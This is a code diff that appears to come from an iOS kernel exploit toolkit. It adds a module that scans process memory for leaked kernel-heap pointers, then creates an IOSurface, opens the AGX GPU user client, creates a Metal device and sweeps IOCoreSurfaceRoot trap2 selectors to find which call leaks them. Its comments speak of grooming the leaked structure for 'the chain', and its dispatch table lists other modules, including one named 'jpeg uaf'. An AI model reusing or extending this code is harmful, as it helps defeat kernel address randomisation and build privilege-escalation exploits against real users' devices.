@@ -4697,6 +4697,126 @@ NSString *ModKptrVerify(void) {
     return out;
 }
 
+// ---- which operation puts the kernel pointers in our memory? ---------------
+// Ten strict kernel-heap pointers are now confirmed, byte-stable across runs,
+// and the same value appears in five different buffers.  What is not known is
+// WHICH call puts them there - and that matters, because a buffer the kernel
+// fills on demand is a reproducible leak and a structure we can groom.
+//
+// This scans strictly, then performs one candidate operation at a time and
+// re-scans after each, reporting the delta.  The candidates are the operations
+// the chain actually performs: creating an IOSurface, opening the AGX user
+// client, creating a Metal device, and issuing an IOSurfaceRoot trap2 call.
+static int kptrStrictCount(uint64_t *firstOut) {
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+    int strict = 0;
+    mach_vm_address_t addr = 0;
+    while (1) {
+        mach_vm_size_t sz = 0;
+        mach_port_t obj = 0;
+        vm_region_basic_info_data_t info;
+        mach_msg_type_number_t cnt = VM_REGION_BASIC_INFO_COUNT_64;
+        if (mach_vm_region(mach_task_self(), &addr, &sz,
+                           VM_REGION_BASIC_INFO_64,
+                           (vm_region_info_t)&info, &cnt, &obj) != KERN_SUCCESS) break;
+        if ((info.protection & VM_PROT_READ) && sz > 0) {
+            kptr_guard_armed = 1;
+            if (sigsetjmp(kptr_guard, 1) == 0) {
+                uint64_t *p = (uint64_t *)addr;
+                size_t n = sz / 8;
+                for (size_t i = 0; i < n; i++) {
+                    uint64_t v = p[i];
+                    if ((uint32_t)(v >> 32) != 0xfffffff0) continue;
+                    if (v == 0xfffffff0ffffffffULL ||
+                        v == 0xffffffffffffffffULL ||
+                        v == 0xfffffff000000000ULL) continue;
+                    uint32_t lo = (uint32_t)v;
+                    if (lo == 0 || lo < 0x7000000u || lo > 0x8000000u) continue;
+                    if (strict == 0 && firstOut) *firstOut = v;
+                    strict++;
+                }
+            } else { /* skip */ }
+            kptr_guard_armed = 0;
+        }
+        addr += sz;
+        if (addr == 0 || addr > 0x6000000000ULL) break;
+    }
+    return strict;
+}
+
+NSString *ModKptrSource(void) {
+    NSMutableString *out = [NSMutableString string];
+    uint64_t first = 0;
+    int base = kptrStrictCount(&first);
+    [out appendFormat:@"baseline: %d strict pointers (first %#llx)\n",
+        base, (unsigned long long)first];
+
+    // 1. IOSurface
+    {
+        NSDictionary *props = @{
+            (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(256),
+            (id)kIOSurfaceBytesPerElement: @4,
+            (id)kIOSurfacePixelFormat: @(0x42475241)};
+        IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+        int n = kptrStrictCount(NULL);
+        [out appendFormat:@"after IOSurfaceCreate: %d (%+d)\n", n, n - base];
+        if (s) CFRelease(s);
+    }
+
+    // 2. AGX user client
+    {
+        uint32_t t = 0;
+        io_connect_t c = gpu_open_agx(&t);
+        int n = kptrStrictCount(NULL);
+        [out appendFormat:@"after AGX user client (type %u): %d (%+d)\n", t, n, n - base];
+        if (c) IOServiceClose(c);
+    }
+
+    // 3. Metal device
+    {
+        id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+        int n = kptrStrictCount(NULL);
+        [out appendFormat:@"after MTLCreateSystemDefaultDevice: %d (%+d)\n",
+            n, n - base];
+        (void)dev;
+    }
+
+    // 4. IOSurfaceRoot trap2 calls
+    {
+        IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                       "IOConnectTrap2");
+        io_connect_t c = 0;
+        if (t2 && openUserClient("IOCoreSurfaceRoot", 0, &c) == 0) {
+            for (uint32_t sel = 0; sel < 24; sel++) t2(c, sel, 2, 2);
+            int n = kptrStrictCount(NULL);
+            [out appendFormat:@"after IOCoreSurfaceRoot trap2 sweep: %d (%+d)\n",
+                n, n - base];
+            IOServiceClose(c);
+        }
+    }
+
+    // 5. a plain malloc'd buffer of the same shape, as a control
+    {
+        size_t n = 4096;
+        uint8_t *b = (uint8_t *)calloc(1, n);
+        if (b) {
+            for (size_t i = 0; i < n; i += 8)
+                *(uint64_t *)(b + i) = 0x1000 + i;
+            int m = kptrStrictCount(NULL);
+            [out appendFormat:@"after control buffer alloc: %d (%+d)\n", m, m - base];
+            free(b);
+        }
+    }
+    [out appendString:@"kptr source done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -4768,6 +4888,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"kptr scan"])         return ModKptrScan();
     if ([name hasPrefix:@"kptr table"])        return ModKptrTable();
     if ([name hasPrefix:@"kptr verify"])       return ModKptrVerify();
+    if ([name hasPrefix:@"kptr source"])       return ModKptrSource();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
